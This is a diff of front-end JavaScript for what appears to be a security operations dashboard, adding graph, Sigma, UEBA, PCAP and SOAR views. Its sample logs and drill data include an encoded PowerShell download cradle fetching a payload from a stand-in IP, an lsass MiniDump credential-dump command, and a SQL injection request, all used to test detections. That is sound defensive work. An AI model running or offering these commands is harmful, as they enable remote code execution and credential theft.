-      total += ingestEventJS({ source_ip: k === 'zero_day_ml' ? '198.51.100.88' : '203.0.113.44', hostname: k === 'zero_day_ml' ? 'API-GW-01' : 'AUTH-01', event_type: k === 'powershell' ? 'process_execution' : (k === 'brute_force' ? 'authentication' : 'web_request'), action: k === 'brute_force' ? 'failed' : 'blocked', port: k === 'brute_force' ? 22 : 8443, message: msg }).alerts.length;
+      const msg = k === 'powershell' ? 'powershell.exe -enc SQBFAFgA download cradle' : (k === 'zero_day_ml' ? 'POST /v1/token payload=9kX7mW2pQrT5nM8vR1zB4cL6hF0jG3sD8fK==' : (k === 'cred_dump' ? 'rundll32.exe comsvcs.dll MiniDump lsass.exe' : 'Failed password for invalid user admin from 203.0.113.44 port 22'));
+      total += ingestEventJS({ source_ip: k === 'zero_day_ml' ? '198.51.100.88' : '203.0.113.44', hostname: k === 'zero_day_ml' ? 'API-GW-01' : 'AUTH-01', event_type: (k === 'powershell' || k === 'cred_dump') ? 'process_execution' : (k === 'brute_force' ? 'authentication' : 'web_request'), action: k === 'brute_force' ? 'failed' : 'blocked', port: k === 'brute_force' ? 22 : 8443, message: msg }).alerts.length;
     }
     return { generated: total, message: `Generated safe telemetry drill (${k}) with live detection + anomaly scoring.` };
   }
   return {};
+}
+
+let sseSource = null;
+function startSseStream() {
+  if (sseSource || typeof EventSource === 'undefined' || isLiveDemo) return;
+  try {
+    sseSource = new EventSource('/api/stream');
+    sseSource.onmessage = (ev) => {
+      try {
+        const d = JSON.parse(ev.data);
+        if (d.type === 'connected') $('sse-text').textContent = 'SSE Stream Live';
+        else if (d.type === 'alert') { $('sse-text').textContent = `ALERT: ${d.detection_name}`; load(); }
+        else if (d.type === 'soar') { $('sse-text').textContent = `SOAR: ${d.action_id}`; }
+      } catch (_) {}
+    };
+    sseSource.onerror = () => { $('sse-text').textContent = 'SSE Standby'; };
+  } catch (_) {}
 }
 
 function show(v) {
@@ -888,23 +1131,31 @@ function show(v) {
   document.querySelectorAll('.nav button').forEach(x => x.classList.toggle('active', x.dataset.view === v));
   const titles = {
     dashboard: 'Security Operations Overview',
-    alerts: 'Security Alerts & AI Triage',
+    alerts: 'Security Alerts & SOAR Triage',
+    graph: 'Kill-Chain Blast Radius Graph',
     events: 'Normalized Event Telemetry',
     incidents: 'Incident Management Queue',
     copilot: 'AI SOC Analyst Copilot',
-    ingest: 'Live Host Collector & Raw Log Pipeline',
-    rules: 'Detection Rules & Thresholds',
+    sigma: 'Sigma Rule Compiler & Hunter',
+    ueba: 'UEBA Entity Behavioral Baselines',
+    pcap: 'Binary .PCAP Dissector & SOAR Audit',
+    ingest: 'Live Host Collector & Raw Logs',
+    rules: 'Detection Rules Coverage',
     intel: 'Threat Intelligence & Enrichment',
     mitre: 'MITRE ATT&CK Coverage Matrix',
     hosts: 'Monitored Host Risk Inventory',
-    reports: 'Incident Response Reports',
-    settings: 'AI Backend & ML Model Settings'
+    reports: 'Incident Response & SOAR Reports',
+    settings: 'AI & Engine Configuration'
   };
   $('title').textContent = titles[v] || v;
   $('view-label').textContent = v.toUpperCase();
   if (v === 'alerts') loadAlerts();
+  if (v === 'graph') loadGraph();
   if (v === 'events') loadEvents();
   if (v === 'incidents') loadIncidents();
+  if (v === 'sigma') loadSigmaStudio();
+  if (v === 'ueba') loadUeba();
+  if (v === 'pcap') loadSoarAudit();
   if (v === 'rules') loadRules();
   if (v === 'intel') loadIntel();
   if (v === 'mitre') loadMitre();
@@ -967,9 +1218,7 @@ function chart(id, type, labels, data, barColor) {
         data,
         borderColor: barColor || '#3ee097',
         backgroundColor: type === 'doughnut' ? ['#ff5d6c', '#ff9b76', '#f6bd55', '#3ee097'] : (barColor || (type === 'bar' ? '#f6bd55' : 'rgba(62,224,151,.18)')),
-        borderWidth: 2,
-        fill: type === 'line',
-        tension: 0.35
+        borderWidth: 2, fill: type === 'line', tension: 0.35
       }]
     },
     options: {
@@ -981,6 +1230,197 @@ function chart(id, type, labels, data, barColor) {
       }
     }
   });
+}
+
+// Kill-Chain Graph Interactive Canvas Renderer
+let _graphLayout = [];
+async function loadGraph() {
+  const g = await api('/api/graph');
+  $('graph-stats').textContent = `${g.stats.total_nodes} nodes · ${g.stats.total_edges} edges · Top source: ${g.stats.top_attacker_ip}`;
+  const cv = $('graphCanvas');
+  const ctx = cv.getContext('2d');
+  const W = cv.width, H = cv.height;
+  ctx.clearRect(0, 0, W, H);
+
+  const cols = { ip: 0.14, user: 0.38, host: 0.64, technique: 0.87 };
+  const grouped = { ip: [], user: [], host: [], technique: [] };
+  (g.nodes || []).forEach(n => (grouped[n.kind] || grouped.host).push(n));
+
+  _graphLayout = [];
+  const posMap = {};
+  Object.entries(grouped).forEach(([kind, list]) => {
+    const x = W * (cols[kind] || 0.5);
+    const usableH = H - 55;
+    const step = usableH / Math.max(list.length + 1, 2);
+    const nodeR = list.length > 6 ? 12 : (list.length > 4 ? 15 : 19);
+    list.forEach((n, idx) => {
+      const y = 36 + step * (idx + 1);
+      const item = { ...n, x, y, r: n.kind === 'technique' ? Math.max(nodeR, 16) : nodeR };
+      posMap[n.id] = item;
+      _graphLayout.push(item);
+    });
+  });
+
+  // Column labels
+  ctx.fillStyle = '#6c8b79';
+  ctx.font = 'bold 11px ui-monospace, monospace';
+  ctx.textAlign = 'center';
+  [['SOURCE IP', 0.14], ['IDENTITY', 0.38], ['HOST', 0.64], ['MITRE TTP', 0.87]].forEach(([lbl, cx]) => ctx.fillText(lbl, W * cx, 20));
+
+  // Edges
+  (g.edges || []).forEach(e => {
+    const s = posMap[e.source], t = posMap[e.target];
+    if (!s || !t) return;
+    ctx.beginPath();
+    ctx.moveTo(s.x, s.y);
+    ctx.bezierCurveTo((s.x + t.x) / 2, s.y, (s.x + t.x) / 2, t.y, t.x, t.y);
+    ctx.strokeStyle = e.severity === 'CRITICAL' ? 'rgba(255,93,108,0.75)' : (e.severity === 'HIGH' ? 'rgba(246,189,85,0.65)' : 'rgba(62,224,151,0.45)');
+    ctx.lineWidth = Math.min(3.5, 1.3 + (e.count || 1) * 0.4);
+    ctx.stroke();
+  });
+
+  // Nodes + high-contrast label pills
+  const kindColors = { ip: '#ff5d6c', user: '#f6bd55', host: '#58b4ff', technique: '#3ee097' };
+  _graphLayout.forEach(n => {
+    const col = kindColors[n.kind] || '#3ee097';
+    ctx.beginPath();
+    ctx.arc(n.x, n.y, n.r, 0, Math.PI * 2);
+    ctx.fillStyle = '#0c1a14';
+    ctx.fill();
+    ctx.lineWidth = 2.4;
+    ctx.strokeStyle = col;
+    ctx.stroke();
+
+    ctx.font = 'bold 10.5px ui-monospace, monospace';
+    ctx.textAlign = 'center';
+    const lines = String(n.label).split('\n');
+    lines.forEach((ln, i) => {
+      const txt = ln.slice(0, 19);
+      const tw = ctx.measureText(txt).width + 10;
+      const ly = n.y + n.r + 12 + i * 13;
+      ctx.fillStyle = 'rgba(7, 17, 13, 0.88)';
+      ctx.fillRect(n.x - tw / 2, ly - 9, tw, 12);
+      ctx.fillStyle = '#eef5f0';
+      ctx.fillText(txt, n.x, ly);
+    });
+  });
+
+  cv.onclick = (ev) => {
+    const rect = cv.getBoundingClientRect();
+    const cx = (ev.clientX - rect.left) * (cv.width / rect.width);
+    const cy = (ev.clientY - rect.top) * (cv.height / rect.height);
+    const hit = _graphLayout.find(n => Math.hypot(n.x - cx, n.y - cy) <= n.r + 10);
+    if (hit) {
+      const conns = (g.edges || []).filter(e => e.source === hit.id || e.target === hit.id);
+      $('graph-inspector').innerHTML = `<b>Selected ${esc(hit.kind.toUpperCase())}:</b> <code class="ip">${esc(hit.label)}</code> · Risk <b>${esc(hit.risk)}/100</b> · Connected Kill-Chain Edges: <b>${conns.length}</b>`;
+    }
+  };
+}
+
+// Sigma Studio
+let _sigmaCache = [];
+async function loadSigmaStudio() {
+  _sigmaCache = await api('/api/sigma/rules');
+  $('sigma-preset-chips').innerHTML = _sigmaCache.map((r, i) => `<button class="chip-btn" onclick="selectSigmaPreset(${i})">${esc(r.id)}: ${esc(r.title)}</button>`).join('');
+  if (_sigmaCache.length && !$('sigma-yaml-editor').value.trim()) selectSigmaPreset(0);
+}
+function selectSigmaPreset(idx) {
+  const r = _sigmaCache[idx];
+  if (r) $('sigma-yaml-editor').value = r.raw_yaml || '';
+}
+async function compileSigmaRuleUI() {
+  const raw = $('sigma-yaml-editor').value.trim();
+  if (!raw) return toast('Enter Sigma YAML rule first');
+  const res = await api('/api/sigma/compile', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ yaml: raw, execute: true }) });
+  if (res.error) return toast(res.error);
+  $('sigma-sql-preview').innerHTML = `<b>${esc(res.title)}</b> [${sev(res.severity)} · <span class="ip">${esc(res.mitre?.technique)}</span>]<br><small style="color:var(--muted)">Compiled SQLite WHERE:</small><br><code class="ip">${esc(res.sql_where)}</code><br><small style="color:var(--muted)">Params: ${esc(JSON.stringify(res.sql_params))}</small>`;
+  $('sigma-match-count').textContent = `${res.match_count} SQLite match(es)`;
+  $('sigma-matches-table').innerHTML = (res.matches || []).map(m => `<tr><td><small>${esc(new Date(m.timestamp).toLocaleTimeString())}</small></td><td>${esc(m.event_type)}</td><td class="ip">${esc(m.source_ip)}</td><td>${esc(m.hostname)}</td><td>${mlBadge(m.ml_score)}</td><td>${esc(m.message)}</td></tr>`).join('') || '<tr><td colspan="6" style="color:var(--muted)">No matching telemetry rows found for this Sigma condition.</td></tr>';
+}
+
+// UEBA
+async function loadUeba() {
+  const data = await api('/api/ueba/entities');
+  $('ueba-summary').textContent = `${data.summary?.total_entities || 0} entities · ${data.summary?.high_risk_users || 0} high-risk user(s) · ${data.summary?.high_risk_hosts || 0} high-risk host(s)`;
+  $('ueba-users-table').innerHTML = (data.users || []).map(u => `
+    <tr>
+      <td><b>${esc(u.entity)}</b></td>
+      <td>${esc(u.event_count)}</td>
+      <td class="ip">${u.peer_z_score >= 0 ? '+' : ''}${esc(u.peer_z_score)}σ</td>
+      <td>${esc(u.off_hours_events)}</td>
+      <td>${Math.round((u.failure_rate || 0) * 100)}%</td>
+      <td>${mlBadge(u.avg_ml_score)}</td>
+      <td><b>${esc(u.ueba_risk_score)}/100</b></td>
+      <td>${sev(u.ueba_risk_score >= 75 ? 'CRITICAL' : (u.ueba_risk_score >= 50 ? 'MEDIUM' : 'LOW'))} ${esc(u.status)}</td>
+      <td><small>${esc((u.reasons || []).join('; '))}</small></td>
+    </tr>`).join('');
+  $('ueba-hosts-table').innerHTML = (data.hosts || []).map(h => `
+    <tr>
+      <td><b>${esc(h.entity)}</b></td>
+      <td>${esc(h.event_count)}</td>
+      <td>${esc(h.active_alerts)}</td>
+      <td class="ip">${esc((h.external_ips || []).join(', ') || 'Internal')}</td>
+      <td>${mlBadge(h.avg_ml_score)}</td>
+      <td><b>${esc(h.ueba_risk_score)}/100</b></td>
+      <td>${sev(h.ueba_risk_score >= 75 ? 'CRITICAL' : (h.ueba_risk_score >= 50 ? 'MEDIUM' : 'LOW'))} ${esc(h.status)}</td>
+      <td><small>${esc((h.reasons || []).join('; '))}</small></td>
+    </tr>`).join('');
+}
+
+// PCAP Wire & SOAR
+function renderPcapResult(res) {
+  if (res.error) return toast(res.error);
+  const pb = res.protocol_breakdown || {};
+  const fHtml = (res.findings || []).map(f => `<div>${sev(f.severity)} <b>${esc(f.type)}</b> (${esc(f.source_ip)}): ${esc(f.detail)}</div>`).join('');
+  $('pcap-findings-box').innerHTML = `Dissected <b>${esc(res.packet_count)}</b> packets (TCP: ${pb.TCP || 0}, UDP: ${pb.UDP || 0}) · Ingested <b>${esc(res.events_ingested)}</b> flow events · Alerts triggered: <b class="danger-txt">${esc(res.alerts_triggered)}</b>${fHtml ? '<hr style="border-color:var(--line)">' + fHtml : ''}`;
+  $('pcap-packets-table').innerHTML = (res.packets || []).map(p => `<tr><td><span class="pill" style="padding:2px 6px;font-size:10px">${esc(p.protocol)}</span></td><td class="ip">${esc(p.src_ip)}${p.sport ? ':' + p.sport : ''}</td><td class="ip">${esc(p.dst_ip)}${p.dport ? ':' + p.dport : ''}</td><td>${esc(p.length)}B</td><td><small>${esc(p.summary)}</small></td></tr>`).join('');
+  toast(`Analyzed ${res.packet_count} PCAP packets`);
+  load();
+}
+async function analyzeSamplePcap() {
+  const res = await api('/api/pcap/analyze', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ sample: true }) });
+  renderPcapResult(res);
+}
+async function analyzeUploadedPcap() {
+  const f = $('pcap-file-input').files && $('pcap-file-input').files[0];
+  if (!f) return toast('Choose a .pcap file first');
+  if (isLiveDemo) {
+    try { renderPcapResult(dissectPcapJS(await f.arrayBuffer())); } catch (e) { toast(e.message); }
+    return;
+  }
+  const fd = new FormData();
+  fd.append('file', f);
+  const res = await fetch('/api/pcap/analyze', { method: 'POST', body: fd });
+  renderPcapResult(await res.json());
+}
+
+async function runSoarAction(playbookId, target, alertId = '') {
+  const pb = playbookId || $('soar-pb-select').value;
+  const tgt = target || $('soar-target-input').value.trim();
+  if (!tgt) return toast('Provide a target IP, Host, or Username');
+  const res = await api('/api/soar/execute', {
+    method: 'POST', headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ playbook_id: pb, target: tgt, alert_id: alertId })
+  });
+  if (res.error) return toast(res.error);
+  if ($('soar-last-box')) {
+    $('soar-last-box').innerHTML = `Executed <b>${esc(res.action_id)}</b> (${esc(pb)}) on <code class="ip">${esc(res.target)}</code><br><small>SHA-256: <code class="ip">${esc(res.audit_hash)}</code></small>${(res.commands || []).map(c => `<div class="cmd-box"><code>${esc(c)}</code><button class="btn secondary sm" onclick="copyText(${JSON.stringify(c)})">Copy</button></div>`).join('')}`;
+  }
+  toast(`SOAR ${res.action_id} logged & executed!`);
+  loadSoarAudit();
+  loadAlerts();
+  load();
+}
+async function loadSoarAudit() {
+  const list = await api('/api/soar/audit');
+  $('soar-audit-table').innerHTML = (list || []).map(s => `
+    <tr>
+      <td class="ip">${esc(s.id)}</td>
+      <td><b>${esc(s.playbook_name || s.playbook_id)}</b></td>
+      <td class="ip">${esc(s.target)}</td>
+      <td><small>${esc(s.changes)}</small></td>
+      <td><code class="ip" title="${esc(s.entry_hash)}">${esc((s.entry_hash || '').slice(0, 14))}…</code></td>
+    </tr>`).join('') || '<tr><td colspan="5" style="color:var(--muted)">No SOAR playbooks executed yet.</td></tr>';
 }
 
 async function loadAlerts() {
@@ -1001,7 +1441,10 @@ async function loadAlerts() {
           <option ${x.status==='False Positive'?'selected':''}>False Positive</option>
         </select>
       </td>
-      <td><button class="btn sm" onclick="openTriage('${esc(x.id)}')">🧠 AI Triage</button></td>
+      <td style="white-space:nowrap">
+        <button class="btn sm" onclick="openTriage('${esc(x.id)}')">🧠 AI Triage</button>
+        <button class="btn danger sm" onclick="runSoarAction('block_ip_perimeter','${esc(x.source_ip)}','${esc(x.id)}')">🛡 Block</button>
+      </td>
     </tr>`).join('');
 }
 
@@ -1048,17 +1491,16 @@ async function loadIncidents() {
 
 async function updateIncident(id, statusVal) {
   await api('/api/incidents/' + id, { method: 'PATCH', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ status: statusVal }) });
-  toast('Incident status updated');
+  toast('Incident updated');
   loadIncidents();
 }
 
 async function createIncident(prefill = {}) {
   await api('/api/incidents', {
-    method: 'POST',
-    headers: { 'Content-Type': 'application/json' },
+    method: 'POST', headers: { 'Content-Type': 'application/json' },
     body: JSON.stringify({ title: prefill.title || 'Analyst-created investigation', severity: prefill.severity || 'HIGH', detection_source: prefill.detection_source || 'Manual', affected_host: prefill.affected_host || 'Unknown', source_ip: prefill.source_ip || 'Unknown', notes: prefill.notes || '' })
   });
-  toast('Incident created cleanly');
+  toast('Incident created');
   loadIncidents();
   load();
 }
@@ -1075,7 +1517,6 @@ async function loadRules() {
       <td><button class="btn secondary sm" onclick="toggleRule('${esc(x.id)}', ${x.enabled ? 'false' : 'true'})">${x.enabled ? '● Enabled' : '○ Disabled'}</button></td>
     </tr>`).join('');
 }
-
 async function toggleRule(rid, enable) {
   await api('/api/rules/' + rid, { method: 'PATCH', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ enabled: enable }) });
   toast(`Rule ${rid} ${enable ? 'enabled' : 'disabled'}`);
@@ -1088,14 +1529,13 @@ async function loadIntel(q = '') {
     <tr>
       <td class="ip">${esc(x.indicator)}</td>
       <td>${esc(x.type)}</td>
-      <td>${sev(x.reputation === 'Malicious' ? 'CRITICAL' : (x.reputation === 'Clean' ? 'LOW' : 'MEDIUM'))} ${esc(x.reputation)}</td>
-      <td class="${x.risk_score >= 70 ? 'danger' : ''}"><b>${esc(x.risk_score)}</b>/100</td>
+      <td>${sev(x.reputation.includes('Malicious') || x.reputation.includes('Blocked') ? 'CRITICAL' : (x.reputation === 'Clean' ? 'LOW' : 'MEDIUM'))} ${esc(x.reputation)}</td>
+      <td class="${x.risk_score >= 70 ? 'danger-txt' : ''}"><b>${esc(x.risk_score)}</b>/100</td>
       <td>${esc(x.last_seen || x.first_seen)}</td>
       <td>${esc(x.related_alerts)}</td>
       <td>${esc(x.context)}</td>
     </tr>`).join('');
 }
-
 async function enrichIoc() {
   const ind = $('enrich-ioc-input').value.trim();
   if (!ind) return toast('Enter an IP or domain first');
@@ -1107,13 +1547,7 @@ async function enrichIoc() {
 
 async function loadMitre() {
   const a = await api('/api/mitre');
-  $('mitre-table').innerHTML = a.map(x => `
-    <tr>
-      <td class="ip">${esc(x.technique_id)}</td>
-      <td>${esc(x.technique_name)}</td>
-      <td><b>${esc(x.detection_count)}</b></td>
-      <td><small>${esc(x.related_alerts || '')}</small></td>
-    </tr>`).join('');
+  $('mitre-table').innerHTML = a.map(x => `<tr><td class="ip">${esc(x.technique_id)}</td><td>${esc(x.technique_name)}</td><td><b>${esc(x.detection_count)}</b></td><td><small>${esc(x.related_alerts || '')}</small></td></tr>`).join('');
 }
 
 async function loadHosts() {
@@ -1122,36 +1556,27 @@ async function loadHosts() {
     const col = h.risk_score >= 75 ? '#ff5d6c' : (h.risk_score >= 45 ? '#f6bd55' : '#3ee097');
     return `
       <tr>
-        <td><b>${esc(h.hostname)}</b></td>
-        <td>${esc(h.event_count)}</td>
-        <td>${esc(h.active_alerts)}</td>
-        <td class="danger"><b>${esc(h.critical_alerts)}</b></td>
-        <td>${mlBadge(h.max_ml_score)}</td>
+        <td><b>${esc(h.hostname)}</b></td><td>${esc(h.event_count)}</td><td>${esc(h.active_alerts)}</td>
+        <td class="danger-txt"><b>${esc(h.critical_alerts)}</b></td><td>${mlBadge(h.max_ml_score)}</td>
         <td><span class="risk-bar"><span class="risk-fill" style="width:${h.risk_score}%;background:${col}"></span></span><b>${h.risk_score}%</b></td>
         <td>${sev(h.critical_alerts > 0 ? 'CRITICAL' : (h.risk_score >= 65 ? 'HIGH' : 'LOW'))} ${esc(h.status)}</td>
         <td><small>${esc(new Date(h.last_seen).toLocaleString())}</small></td>
       </tr>`;
-  }).join('') || '<tr><td colspan="8" style="color:var(--muted)">No host telemetry yet. Run Live Host Scan or Ingest Logs.</td></tr>';
+  }).join('');
 }
 
 async function openTriage(aid) {
   $('triageModal').classList.add('open');
   $('triage-meta').textContent = `ALERT TRIAGE // ${aid}`;
-  $('triage-body').innerHTML = 'Running IsolationForest ML Attribution + TF-IDF MITRE RAG Playbook Synthesis…';
-  const prefs = getAiPrefs();
-  const res = await api('/api/ai/triage', {
-    method: 'POST',
-    headers: { 'Content-Type': 'application/json' },
-    body: JSON.stringify({ alert_id: aid, ...prefs })
-  });
+  $('triage-body').innerHTML = 'Running IsolationForest ML Attribution + TF-IDF MITRE RAG Synthesis…';
+  const res = await api('/api/ai/triage', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ alert_id: aid, ...getAiPrefs() }) });
   if (res.error) { $('triage-body').textContent = res.error; return; }
   $('triage-title').textContent = `AI Investigation — ${res.alert_id} [${res.backend_used}]`;
-  const cmds = (res.remediation_commands || []).map(c => `
-    <div style="margin-top:8px"><small style="color:var(--muted)">${esc(c.os)}</small>
-      <div class="cmd-box"><code>${esc(c.cmd)}</code><button class="btn secondary sm" onclick="copyText(${JSON.stringify(c.cmd)})">Copy</button></div>
-    </div>`).join('');
+  const cmds = (res.remediation_commands || []).map(c => `<div style="margin-top:8px"><small style="color:var(--muted)">${esc(c.os)}</small><div class="cmd-box"><code>${esc(c.cmd)}</code><button class="btn secondary sm" onclick="copyText(${JSON.stringify(c.cmd)})">Copy</button></div></div>`).join('');
   const chain = (res.kill_chain || []).map(k => `<li style="margin:4px 0"><small>${esc(k.timestamp)}</small> — <b>${esc(k.event_type)}/${esc(k.action)}</b>: <code>${esc(k.message)}</code></li>`).join('');
   const reasons = (res.ml_analysis?.reasons || []).map(r => `<span class="chip-btn">${esc(r)}</span>`).join('');
+  const allAlerts = await api('/api/alerts');
+  const al = allAlerts.find(x => x.id === aid) || {};
   $('triage-body').innerHTML = `
     <div style="display:flex;gap:10px;flex-wrap:wrap;margin-bottom:10px">
       ${mlBadge(res.ml_analysis?.score)}
@@ -1162,30 +1587,25 @@ async function openTriage(aid) {
     <h4 style="margin:14px 0 6px">ML Feature Attributions</h4>
     <div class="chip-row">${reasons}</div>
     <h4 style="margin:14px 0 6px">Correlated Kill-Chain Sequence</h4>
-    <ul style="padding-left:18px;margin:0;color:#cde3d6">${chain || '<li>Single isolated event</li>'}</ul>
-    <h4 style="margin:14px 0 6px">Immediate Containment Playbook &amp; Commands</h4>
+    <ul style="padding-left:18px;margin:0;color:#cde3d6">${chain || '<li>Single event</li>'}</ul>
+    <h4 style="margin:14px 0 6px">Containment Playbook &amp; Commands</h4>
     <ul style="padding-left:18px;margin:0;color:#cde3d6">${(res.containment_steps || []).map(s => `<li>${esc(s)}</li>`).join('')}</ul>
     ${cmds}
-    <div style="margin-top:14px;display:flex;gap:8px;justify-content:flex-end">
-      <button class="btn" onclick="createIncident({title:'Escalated ${esc(res.alert_id)}',severity:'CRITICAL',detection_source:'AI Triage'});closeTriage();">Escalate to Incident</button>
+    <div style="margin-top:14px;display:flex;gap:8px;flex-wrap:wrap;justify-content:flex-end">
+      <button class="btn danger sm" onclick="runSoarAction('block_ip_perimeter','${esc(al.source_ip || '185.220.101.4')}','${esc(aid)}');closeTriage();">🛡 SOAR: Block IP</button>
+      <button class="btn amber sm" onclick="runSoarAction('isolate_compromised_host','${esc(al.destination || 'WS-042')}','${esc(aid)}');closeTriage();">🔒 SOAR: Isolate Host</button>
+      <button class="btn sm" onclick="createIncident({title:'Escalated ${esc(aid)}',severity:'CRITICAL',detection_source:'AI Triage'});closeTriage();">＋ Escalate Incident</button>
     </div>`;
 }
 function closeTriage() { $('triageModal').classList.remove('open'); }
-function copyText(txt) {
-  if (navigator.clipboard) navigator.clipboard.writeText(txt);
-  toast('Containment command copied');
-}
+function copyText(txt) { if (navigator.clipboard) navigator.clipboard.writeText(txt); toast('Command copied'); }
 
 function askPreset(txt) { $('copilot-q').value = txt; askCopilot(); }
 async function askCopilot() {
   const q = $('copilot-q').value.trim();
   if (!q) return;
-  $('copilot-answer').textContent = 'Analyzing SQLite telemetry & running TF-IDF MITRE retrieval…';
-  const res = await api('/api/ai/ask', {
-    method: 'POST',
-    headers: { 'Content-Type': 'application/json' },
-    body: JSON.stringify({ question: q, ...getAiPrefs() })
-  });
+  $('copilot-answer').textContent = 'Analyzing SQLite telemetry & running TF-IDF MITRE RAG…';
+  const res = await api('/api/ai/ask', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ question: q, ...getAiPrefs() }) });
   $('copilot-backend-tag').textContent = `Backend: ${res.backend_used || 'local-ml-rag'}`;
   $('copilot-answer').innerHTML = esc(res.answer || res.error).replace(/\*\*(.*?)\*\*/g, '<b>$1</b>').replace(/`([^`]+)`/g, '<code style="color:var(--green)">$1</code>').replace(/\n/g, '<br>');
   const alHtml = (res.matched_alerts || []).map(a => `<div style="margin-bottom:8px">${sev(a.severity)} <b>${esc(a.detection_name)}</b> (${esc(a.source_ip)} → ${esc(a.destination)}) <button class="btn secondary sm" onclick="openTriage('${esc(a.id)}')">Triage</button></div>`).join('');
@@ -1195,20 +1615,13 @@ async function askCopilot() {
 
 function fillSampleLog(kind) {
   const samples = {
-    ssh: [
-      'Dec  9 14:11:01 auth-01 sshd[812]: Failed password for invalid user admin from 203.0.113.99 port 51011 ssh2',
-      'Dec  9 14:11:03 auth-01 sshd[812]: Failed password for invalid user admin from 203.0.113.99 port 51012 ssh2',
-      'Dec  9 14:11:05 auth-01 sshd[812]: Failed password for invalid user admin from 203.0.113.99 port 51013 ssh2',
-      'Dec  9 14:11:07 auth-01 sshd[812]: Failed password for invalid user admin from 203.0.113.99 port 51014 ssh2',
-      'Dec  9 14:11:09 auth-01 sshd[812]: Failed password for invalid user admin from 203.0.113.99 port 51015 ssh2'
-    ].join('\n'),
-    nginx: '185.220.101.4 - - [09/Dec/2026:14:20:01 +0000] "GET /products?id=1%20UNION%20SELECT%20username,password%20FROM%20users HTTP/1.1" 403 421 "-" "sqlmap/1.7"',
-    ps: 'powershell.exe -NoP -NonI -W Hidden -enc SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAApAC4ARABvAHcAbgBsAG8AYQBkAFMAdAByAGkAbgBnACgAJwBoAHQAdABwADoALwAvADEAOQA4AC4ANQAxAC4AMQAwADAALgA2ADYALwBwAGEAeQBsAG8AYQBkAC4AcABzADEAJwApAA==',
-    exfil: '{"ip":"10.24.9.50","url":"/hr/payroll/salary_dump.csv","method":"GET","status":200,"user_agent":"curl/8.4.0"}'
+    ssh: ['Dec  9 14:11:01 auth-01 sshd[812]: Failed password for invalid user admin from 203.0.113.99 port 51011 ssh2', 'Dec  9 14:11:03 auth-01 sshd[812]: Failed password for invalid user admin from 203.0.113.99 port 51012 ssh2', 'Dec  9 14:11:05 auth-01 sshd[812]: Failed password for invalid user admin from 203.0.113.99 port 51013 ssh2', 'Dec  9 14:11:07 auth-01 sshd[812]: Failed password for invalid user admin from 203.0.113.99 port 51014 ssh2', 'Dec  9 14:11:09 auth-01 sshd[812]: Failed password for invalid user admin from 203.0.113.99 port 51015 ssh2'].join('\n'),
+    nginx: '185.220.101.4 - - [09/Dec/2026:14:20:01 +0000] "GET /products?id=1 UNION SELECT username,password FROM users HTTP/1.1" 403 421 "-" "sqlmap/1.7"',
+    ps: 'powershell.exe -NoP -NonI -W Hidden -enc SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAApACkA downloadstring',
+    cred: 'rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump lsass.exe dump.bin full'
   };
   $('raw-logs-input').value = samples[kind] || '';
 }
-
 function loadLogFile(input) {
   const f = input.files && input.files[0];
   if (!f) return;
@@ -1216,81 +1629,57 @@ function loadLogFile(input) {
   r.onload = () => { $('raw-logs-input').value = String(r.result || '').slice(0, 80000); };
   r.readAsText(f);
 }
-
 async function submitRawLogs() {
   const txt = $('raw-logs-input').value.trim();
   if (!txt) return toast('Paste log lines first');
   const res = await api('/api/ingest/raw', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ logs: txt }) });
   $('ingest-result').style.display = 'block';
-  $('ingest-result').innerHTML = `Ingested <b>${esc(res.ingested)}</b> event(s) &bull; Triggered <b class="danger">${esc(res.alerts_triggered)}</b> alert(s). ` +
-    (res.events || []).slice(0, 6).map(e => `<div><small>${esc(e.id)}</small> [${esc(e.event_type)}] ${mlBadge(e.ml_score)} Alerts: ${esc((e.alerts || []).join(', ') || 'None')}</div>`).join('');
+  $('ingest-result').innerHTML = `Ingested <b>${esc(res.ingested)}</b> event(s) &bull; Triggered <b class="danger-txt">${esc(res.alerts_triggered)}</b> alert(s).` + (res.events || []).slice(0, 6).map(e => `<div><small>${esc(e.id)}</small> [${esc(e.event_type)}] ${mlBadge(e.ml_score)} Alerts: ${esc((e.alerts || []).join(', ') || 'None')}</div>`).join('');
   toast(`Ingested ${res.ingested} log event(s)`);
   load();
 }
-
 async function scanLiveHost() {
   const res = await api('/api/collect/host', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: '{}' });
-  if (res.error) {
-    if ($('host-scan-box')) $('host-scan-box').textContent = res.error;
-    return toast(res.error);
-  }
+  if (res.error) { if ($('host-scan-box')) $('host-scan-box').textContent = res.error; return toast(res.error); }
   const msg = `Scanned ${res.hostname} (${res.os}) — CPU ${res.cpu_percent}%, RAM ${res.memory_percent}%, Procs ${res.total_processes_scanned}, Ingested ${res.events_ingested} live events!`;
-  if ($('host-scan-box')) $('host-scan-box').innerHTML = `<b>${esc(res.hostname)}</b> (${esc(res.os)})<br>CPU: ${esc(res.cpu_percent)}% | RAM: ${esc(res.memory_percent)}% | Processes scanned: ${esc(res.total_processes_scanned)}<br>Ingested <b>${esc(res.events_ingested)}</b> real telemetry events | Alerts triggered: <b>${esc(res.alerts_triggered)}</b>`;
+  if ($('host-scan-box')) $('host-scan-box').innerHTML = `<b>${esc(res.hostname)}</b> (${esc(res.os)})<br>CPU: ${esc(res.cpu_percent)}% | RAM: ${esc(res.memory_percent)}% | Processes: ${esc(res.total_processes_scanned)}<br>Ingested <b>${esc(res.events_ingested)}</b> real telemetry events | Alerts: <b>${esc(res.alerts_triggered)}</b>`;
   toast(msg);
   load();
 }
 
 async function loadReportPreview() {
   if (!isLiveDemo) {
-    try {
-      const r = await fetch('/api/reports/export?format=md');
-      if (r.ok) { $('report-preview').textContent = await r.text(); return; }
-    } catch (_) {}
